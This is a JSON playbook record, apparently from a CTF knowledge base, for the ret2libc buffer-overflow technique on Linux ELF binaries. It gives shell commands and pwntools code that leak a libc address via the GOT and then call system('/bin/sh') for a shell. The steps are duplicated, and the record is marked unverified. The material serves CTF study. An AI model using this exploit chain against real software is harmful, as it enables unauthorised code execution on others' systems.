@@ -1,0 +1,456 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [
+    "ret2libc",
+    "return to libc",
+    "buffer overflow ret2libc",
+    "libc leak ROP",
+    "GOT leak",
+    "system /bin/sh"
+  ],
+  "related_techniques": [
+    "rop-chain",
+    "got-overwrite"
+  ],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "checksec output showing NX and the relevant RELRO/PIE state",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Crash offset from cyclic pattern",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Leaked libc pointer and the matching libc version/offset",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "Leaked pointer resolves against the provided libc",
+      "Second stage executes system('/bin/sh')",
+      "Flag file readable from the shell"
+    ],
+    "artifacts": [
+      "leak value",
+      "libc base",
+      "shell"
+    ],
+    "confidence": "high"
+  },
+  "failure_modes": [
+    {
+      "symptom": "Crash inside system with a movaps error",
+      "likely_cause": "Stack misalignment",
+      "alternative": "Prepend a single ret gadget",
+      "next_technique": "ret2dlresolve"
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 20,
+    "max_minutes": 60,
+    "notes": "Faster when libc version is provided; the leak and alignment are the usual time sinks."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "p6-ret2libc-with-a-libc-leak",
+  "technique_id": "TECH-7BF520CC6BD946E5",
+  "name": "ret2libc — buffer overflow to system shell",
+  "category": "pwn",
+  "schema_category": "",
+  "subcategory": "ret2libc",
+  "platform": "Linux ELF (x86/x86-64)",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "ELF",
+    "libc",
+    "ROP",
+    "ASLR"
+  ],
+  "description": "Stack overflow into a ROP chain that first leaks a resolved libc function through the GOT, returns to main for a second input, then calls system('/bin/sh') using the computed libc base. Works when NX is enabled and PIE is off or already leaked.",
+  "concept": "Turn a stack overflow into code execution by leaking a libc address, deriving the libc base, and chaining a second-stage ROP call to system.",
+  "objective": "Get a shell from a non-executable-stack binary by leaking libc and returning to system('/bin/sh').",
+  "prerequisites": [],
+  "indicators": [
+    "Stack overflow with NX enabled",
+    "Binary imports puts/printf/read and has a GOT",
+    "Challenge ships a libc.so.6 or leaks one",
+    "checksec shows Partial/Full RELRO but no canary"
+  ],
+  "flag_method": {
+    "method": "Read the flag from the spawned shell.",
+    "location": "/flag.txt, /home/*/flag.txt, or the challenge working directory.",
+    "format": "PREFIX{placeholder}"
+  },
+  "lessons_learned": [
+    "A leak plus a return to main is the standard two-stage pattern.",
+    "Libc mismatch breaks offsets — always resolve the exact build.",
+    "A single ret gadget fixes most movaps crashes."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "ELF",
+    "url": "https://ir0nstone.gitbook.io/notes/types/stack/return-oriented-programming/ret2libc",
+    "author": "ir0nstone",
+    "license": "see source",
+    "retrieved_at": "2026-11-30T00:00:00+00:00",
+    "content_sha256": "4f7127c06c22505f4d31dc48f1cbee44dcd0b4b739cebfb0da45ad8425223b5c",
+    "usage_note": "Curated gap-fill; source terms: see source.",
+    "source_urls": [
+      "https://ir0nstone.gitbook.io/notes/types/stack/return-oriented-programming/ret2libc"
+    ]
+  },
+  "source_urls": [
+    "https://ir0nstone.gitbook.io/notes/types/stack/return-oriented-programming/ret2libc"
+  ],
+  "source_repository": "local",
+  "author": "ir0nstone",
+  "license": "see source",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Derived from challenge write-ups in the local corpus; method was not independently re-executed.",
+    "evidence": "Corpus prevalence and command patterns extracted from indexed challenge records.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T07:34:30.589545+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Enriched from local challenge-corpus evidence with required checks and timing; procedure was not independently executed. Curated from public documentation/research; not executed. https://ir0nstone.gitbook.io/notes/types/stack/return-oriented-programming/ret2libc",
+  "when": {
+    "signals": [
+      "checksec: NX enabled, No PIE or PIE with leak",
+      "cyclic offset found",
+      "libc version provided"
+    ],
+    "services": [],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "triage",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm mitigations and imports",
+      "action": "Check mitigations and the imported functions that can leak a libc address.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "checksec --file=./vuln && objdump -d ./vuln | grep -E '@plt>|call.*plt' | head",
+      "commands": [
+        {
+          "shell": "checksec --file=./vuln && objdump -d ./vuln | grep -E '@plt>|call.*plt' | head",
+          "description": "",
+          "expected": "NX enabled; puts/printf/write present in PLT; note RELRO and canary."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "NX enabled; puts/printf/write present in PLT; note RELRO and canary.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If Full RELRO, target __free_hook/__malloc_hook or a stack pivot instead.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "offset",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Find the return offset",
+      "action": "Send a cyclic pattern and read the crash offset from the core or debugger.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "pwn cyclic 300 | ./vuln; pwn cyclic -l 0x6161616c",
+      "commands": [
+        {
+          "shell": "pwn cyclic 300 | ./vuln; pwn cyclic -l 0x6161616c",
+          "description": "",
+          "expected": "Offset to the saved return address (commonly 40/72 bytes on 64-bit)."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Offset to the saved return address (commonly 40/72 bytes on 64-bit).",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use gdb-pwndbg: run, then `cyclic -l $rsp`.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "gadgets",
+      "order": 3,
+      "phase": "analysis",
+      "title": "Collect pop rdi; ret and a leak target",
+      "action": "Find a pop rdi; ret gadget for the first argument and the GOT entry of puts/printf.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "ROPgadget --binary ./vuln --only 'pop|ret' | grep 'pop rdi'; objdump -R ./vuln | grep -E 'puts|printf|read'",
+      "commands": [
+        {
+          "shell": "ROPgadget --binary ./vuln --only 'pop|ret' | grep 'pop rdi'; objdump -R ./vuln | grep -E 'puts|printf|read'",
+          "description": "",
+          "expected": "pop rdi; ret gadget address and the GOT slot to leak."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "pop rdi; ret gadget address and the GOT slot to leak.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use __libc_csu_init gadgets if no simple pop rdi exists.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "leak",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Leak libc and return to main",
+      "action": "Build a stage-1 chain: pop rdi; GOT[puts]; puts@plt; main. Read the leaked pointer.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "from pwn import *\nelf = context.binary = ELF('./vuln')\np = process()\nrop = ROP(elf)\nrop.puts(elf.got['puts'])\nrop.call(elf.sym['main'])\np.sendline(flat({ OFFSET: rop.chain() }))\nleak = u64(p.recvline().strip().ljust(8, b'\\x00'))\nlog.info(f'puts leak: {hex(leak)}')",
+      "language": "python",
+      "tool": "",
+      "expected": "A plausible libc pointer (0x7f... on 64-bit).",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If output is truncated, use write(1, got, 8) or a printf format leak.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "base",
+      "order": 5,
+      "phase": "exploitation",
+      "title": "Resolve libc base and system",
+      "action": "Subtract the known puts offset from the leak and build stage 2.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "libc = ELF('./libc.so.6')\nlibc.address = leak - libc.sym['puts']\nlog.success(f'libc base: {hex(libc.address)}')\nrop2 = ROP(libc)\nrop2.call(libc.sym['system'], [next(libc.search(b'/bin/sh'))])\np.sendline(flat({ OFFSET: rop2.chain() }))\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "Shell prompt; run `id` and read the flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Add a `ret` gadget before system for 16-byte stack alignment; or try one_gadget.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "triage",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm mitigations and imports",
+      "action": "Check mitigations and the imported functions that can leak a libc address.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "checksec --file=./vuln && objdump -d ./vuln | grep -E '@plt>|call.*plt' | head",
+      "commands": [
+        {
+          "shell": "checksec --file=./vuln && objdump -d ./vuln | grep -E '@plt>|call.*plt' | head",
+          "description": "",
+          "expected": "NX enabled; puts/printf/write present in PLT; note RELRO and canary."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "NX enabled; puts/printf/write present in PLT; note RELRO and canary.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If Full RELRO, target __free_hook/__malloc_hook or a stack pivot instead.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "offset",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Find the return offset",
+      "action": "Send a cyclic pattern and read the crash offset from the core or debugger.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "pwn cyclic 300 | ./vuln; pwn cyclic -l 0x6161616c",
+      "commands": [
+        {
+          "shell": "pwn cyclic 300 | ./vuln; pwn cyclic -l 0x6161616c",
+          "description": "",
+          "expected": "Offset to the saved return address (commonly 40/72 bytes on 64-bit)."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Offset to the saved return address (commonly 40/72 bytes on 64-bit).",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use gdb-pwndbg: run, then `cyclic -l $rsp`.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "gadgets",
+      "order": 3,
+      "phase": "analysis",
+      "title": "Collect pop rdi; ret and a leak target",
+      "action": "Find a pop rdi; ret gadget for the first argument and the GOT entry of puts/printf.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "ROPgadget --binary ./vuln --only 'pop|ret' | grep 'pop rdi'; objdump -R ./vuln | grep -E 'puts|printf|read'",
+      "commands": [
+        {
+          "shell": "ROPgadget --binary ./vuln --only 'pop|ret' | grep 'pop rdi'; objdump -R ./vuln | grep -E 'puts|printf|read'",
+          "description": "",
+          "expected": "pop rdi; ret gadget address and the GOT slot to leak."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "pop rdi; ret gadget address and the GOT slot to leak.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use __libc_csu_init gadgets if no simple pop rdi exists.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "leak",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Leak libc and return to main",
+      "action": "Build a stage-1 chain: pop rdi; GOT[puts]; puts@plt; main. Read the leaked pointer.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "from pwn import *\nelf = context.binary = ELF('./vuln')\np = process()\nrop = ROP(elf)\nrop.puts(elf.got['puts'])\nrop.call(elf.sym['main'])\np.sendline(flat({ OFFSET: rop.chain() }))\nleak = u64(p.recvline().strip().ljust(8, b'\\x00'))\nlog.info(f'puts leak: {hex(leak)}')",
+      "language": "python",
+      "tool": "",
+      "expected": "A plausible libc pointer (0x7f... on 64-bit).",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If output is truncated, use write(1, got, 8) or a printf format leak.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "base",
+      "order": 5,
+      "phase": "exploitation",
+      "title": "Resolve libc base and system",
+      "action": "Subtract the known puts offset from the leak and build stage 2.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "libc = ELF('./libc.so.6')\nlibc.address = leak - libc.sym['puts']\nlog.success(f'libc base: {hex(libc.address)}')\nrop2 = ROP(libc)\nrop2.call(libc.sym['system'], [next(libc.search(b'/bin/sh'))])\np.sendline(flat({ OFFSET: rop2.chain() }))\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "Shell prompt; run `id` and read the flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Add a `ret` gadget before system for 16-byte stack alignment; or try one_gadget.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "checksec",
+    "pwntools",
+    "ROPgadget",
+    "one_gadget",
+    "libc-database"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-29T13:36:17.000506+00:00",
+  "updated_at": "2026-12-02T07:38:31.009584+00:00"
+}
